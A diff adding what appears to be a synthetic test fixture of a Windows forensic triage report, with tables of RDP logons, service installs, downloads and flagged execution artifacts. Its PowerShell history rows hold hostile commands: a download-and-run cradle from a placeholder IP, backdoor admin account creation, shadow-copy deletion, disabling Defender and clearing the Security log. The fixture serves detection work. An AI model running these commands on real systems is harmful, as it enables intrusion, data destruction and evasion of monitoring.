+     "Google Chrome",
+     "131.0",
+     "Google LLC",
+     "20260101",
+     "",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "failed_logons",
+   "title": "Failed logons by source",
+   "columns": [
+    "Source",
+    "Failures",
+    "Max in window",
+    "First",
+    "Last",
+    "Users"
+   ],
+   "rows": [
+    [
+     "203.0.113.9",
+     "14",
+     "14",
+     "2026-11-30 04:00:00Z",
+     "2026-11-30 04:04:20Z",
+     "administrator"
+    ]
+   ]
+  },
+  {
+   "key": "remote_logons",
+   "title": "Remote logons (RDP, and network logons from public IPs)",
+   "columns": [
+    "Time (UTC)",
+    "Type",
+    "User",
+    "Source IP",
+    "Workstation",
+    "Auth"
+   ],
+   "rows": [
+    [
+     "2026-11-30 04:06:00Z",
+     "10",
+     "WS01\\alice",
+     "203.0.113.9",
+     "",
+     "Negotiate"
+    ]
+   ]
+  },
+  {
+   "key": "rdp_events",
+   "title": "RDP session events",
+   "columns": [
+    "Time (UTC)",
+    "Event",
+    "User",
+    "Address"
+   ],
+   "rows": [
+    [
+     "2026-11-30 04:06:00Z",
+     "1149 auth ok",
+     "WS01\\alice",
+     "203.0.113.9"
+    ]
+   ]
+  },
+  {
+   "key": "service_installs",
+   "title": "Service installations",
+   "columns": [
+    "Time (UTC)",
+    "Event",
+    "Service",
+    "Image",
+    "Account"
+   ],
+   "rows": [
+    [
+     "2026-11-30 13:00:00Z",
+     "7045",
+     "x9",
+     "%COMSPEC% /c powershell -nop -enc dwBoAG8AYQBtAGkA",
+     "LocalSystem"
+    ],
+    [
+     "2026-11-30 13:00:00Z",
+     "7045",
+     "PSEXESVC",
+     "%SystemRoot%\\PSEXESVC.exe",
+     "LocalSystem"
+    ]
+   ]
+  },
+  {
+   "key": "account_changes",
+   "title": "Account creation / group changes",
+   "columns": [
+    "Time (UTC)",
+    "Event",
+    "Account",
+    "By",
+    "Group"
+   ],
+   "rows": [
+    [
+     "2026-11-30 12:00:00Z",
+     "4732 group add",
+     "S-1-5-21-1111-2222-3333-1005",
+     "alice",
+     "Administrators"
+    ],
+    [
+     "2026-11-30 12:00:00Z",
+     "4720 created",
+     "svc_backup",
+     "alice",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "ps_flagged",
+   "title": "Flagged PowerShell history lines",
+   "columns": [
+    "User",
+    "Line",
+    "Command"
+   ],
+   "rows": [
+    [
+     "alice",
+     "5",
+     "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/x.ps1')"
+    ],
+    [
+     "alice",
+     "6",
+     "net user svc_backup P@ssw0rd! /add"
+    ],
+    [
+     "alice",
+     "7",
+     "net localgroup administrators svc_backup /add"
+    ],
+    [
+     "alice",
+     "8",
+     "vssadmin delete shadows /all /quiet"
+    ],
+    [
+     "alice",
+     "9",
+     "Set-MpPreference -DisableRealtimeMonitoring $true"
+    ],
+    [
+     "alice",
+     "10",
+     "wevtutil cl Security"
+    ]
+   ]
+  },
+  {
+   "key": "ps_recent",
+   "title": "Last 40 PowerShell commands per user",
+   "columns": [
+    "User",
+    "Line",
+    "Command"
+   ],
+   "rows": [
+    [
+     "alice",
+     "1",
+     "Get-Process"
+    ],
+    [
+     "alice",
+     "2",
+     "cd C:\\Projects"
+    ],
+    [
+     "alice",
+     "3",
+     "git status"
+    ],
+    [
+     "alice",
+     "4",
+     "whoami /all"
+    ],
+    [
+     "alice",
+     "5",
+     "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/x.ps1')"
+    ],
+    [
+     "alice",
+     "6",
+     "net user svc_backup P@ssw0rd! /add"
+    ],
+    [
+     "alice",
+     "7",
+     "net localgroup administrators svc_backup /add"
+    ],
+    [
+     "alice",
+     "8",
+     "vssadmin delete shadows /all /quiet"
+    ],
+    [
+     "alice",
+     "9",
+     "Set-MpPreference -DisableRealtimeMonitoring $true"
+    ],
+    [
+     "alice",
+     "10",
+     "wevtutil cl Security"
+    ]
+   ]
+  },
+  {
+   "key": "downloads",
+   "title": "Browser downloads",
+   "columns": [
+    "Time (UTC)",
+    "User",
+    "Browser",
+    "Saved as",
+    "URL",
+    "Bytes",
+    "MIME",
+    "Referrer"
+   ],
+   "rows": [
+    [
+     "2026-12-01 06:00:00Z",
+     "alice",
+     "Chrome",
+     "C:\\Users\\alice\\Downloads\\tools.zip",
+     "https://github.com/example/tools/releases/tools.zip",
+     "900000",
+     "application/zip",
+     ""
+    ],
+    [
+     "2026-12-01 05:00:00Z",
+     "alice",
+     "Firefox",
+     "C:\\Users\\alice\\Downloads\\payload.ps1",
+     "https://transfer.sh/abc/payload.ps1",
+     "",
+     "",
+     ""
+    ],
+    [
+     "2026-11-30 07:55:00Z",
+     "alice",
+     "Chrome",
+     "C:\\Users\\alice\\Downloads\\Invoice_2026.docm",
+     "http://203.0.113.50/Invoice_2026.docm",
+     "48000",
+     "application/msword",
+     ""
+    ],
+    [
+     "2026-11-29 10:00:00Z",
+     "alice",
+     "Chrome",
+     "C:\\Users\\alice\\Downloads\\report.pdf",
+     "https://intranet.corp.example/report.pdf",
+     "120000",
+     "application/pdf",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "visits_flagged",
+   "title": "Visits to tunnelling / paste / file-sharing services",
+   "columns": [
+    "Last visit (UTC)",
+    "User",
+    "Browser",
+    "URL",
+    "Title",
+    "Visits",
+    "Matched"
+   ],
+   "rows": [
+    [
+     "2026-12-01 05:00:00Z",
+     "alice",
+     "Firefox",
+     "https://transfer.sh/abc/payload.ps1",
+     "",
+     "1",
+     "transfer.sh"
+    ],
+    [
+     "2026-11-30 08:00:00Z",
+     "alice",
+     "Chrome",
+     "https://pastebin.com/raw/Xy12Ab",
+     "",
+     "1",
+     "pastebin.com"
+    ]
+   ]
+  },
+  {
+   "key": "top_domains",
+   "title": "Most visited domains",
+   "columns": [
+    "Domain",
+    "URLs"
+   ],
+   "rows": [
+    [
+     "github.com",
+     "1"
+    ],
+    [
+     "pastebin.com",
+     "1"
+    ],
+    [
+     "www.google.com",
+     "1"
+    ],
+    [
+     "transfer.sh",
+     "1"
+    ],
+    [
+     "www.mozilla.org",
+     "1"
+    ]
+   ]
+  },
+  {
+   "key": "recycle",
+   "title": "Recycle Bin deletions",
+   "columns": [
+    "Deleted (UTC)",
+    "User",
+    "Original path",
+    "Size",
+    "$I file"
+   ],
+   "rows": [
+    [
+     "2026-12-01 09:00:00Z",
+     "alice",
+     "C:\\Users\\alice\\Desktop\\notes.txt",
+     "12",
+     "$IZZ99XY.txt"
+    ],
+    [
+     "2026-12-01 08:00:00Z",
+     "alice",
+     "C:\\Users\\alice\\Desktop\\tool.exe",
+     "4096",
+     "$IAB12CD.exe"
+    ]
+   ]
+  },
+  {
+   "key": "execution_flagged",
+   "title": "Flagged execution artifacts",
+   "columns": [
+    "Time (UTC)",
+    "Artifact",
+    "Path",
+    "Run count / executed",
+    "SHA1"
+   ],
+   "rows": [
+    [
+     "2026-12-01 07:00:00Z",
+     "Prefetch",
+     "\\USERS\\ALICE\\APPDATA\\ROAMING\\RC\\RCLONE.EXE",
+     "3",
+     ""
+    ],
+    [
+     "2026-11-30 15:00:00Z",
+     "Amcache",
+     "c:\\users\\public\\mimikatz.exe",
+     "",
+     "e3b0c44298fc1c149afbf4c8996fb92427ae41e4"
+    ],
+    [
+     "2026-11-30 08:00:00Z",
+     "ShimCache",
+     "C:\\Users\\alice\\Downloads\\Invoice_2026_viewer.exe",
+     "NA",
+     ""
+    ]
+   ]
+  }
+ ],
+ "analyzers": [
+  {
+   "name": "Evidence integrity & collection coverage",
+   "ran": true,
+   "note": "30 verified, 0 mismatched, 0 missing",
+   "findings": 1
+  },
+  {
+   "name": "Running processes",
+   "ran": true,
+   "note": "19 processes",
+   "findings": 13
+  },
+  {
+   "name": "Network connections, DNS cache and proxies",
+   "ran": true,
+   "note": "5 TCP rows, 3 external",
+   "findings": 6
+  },
+  {
+   "name": "Services and drivers",
+   "ran": true,
+   "note": "6 services, 3 drivers",
+   "findings": 12
+  },
+  {
+   "name": "Persistence: tasks, WMI, autostarts",
+   "ran": true,
+   "note": "",
+   "findings": 11
+  },
+  {
+   "name": "Local accounts and sessions",
+   "ran": true,
+   "note": "4 local users",
+   "findings": 4
+  },
+  {
+   "name": "Defender, firewall, hosts file, remote-access tools",
+   "ran": true,
+   "note": "",
+   "findings": 10
+  },
+  {
+   "name": "Windows event logs",
+   "ran": true,
+   "note": "29 events via EvtxECmd CSV (1 files)",
+   "findings": 16
+  },
+  {
+   "name": "PowerShell (PSReadLine) history",
+   "ran": true,
+   "note": "1 history files, 10 lines",
+   "findings": 6
+  },
+  {
+   "name": "Browser history and downloads",
+   "ran": true,
+   "note": "2 databases",
+   "findings": 5
+  },
+  {
+   "name": "Recycle Bin",
+   "ran": true,
+   "note": "2 deleted items",
+   "findings": 1
+  },
+  {
+   "name": "Execution artifacts (EZ Tools CSV: Prefetch, Amcache, ShimCache)",
+   "ran": true,
+   "note": "PECmd 1, Amcache 1, ShimCache 1",
+   "findings": 5
+  }
+ ]
+}
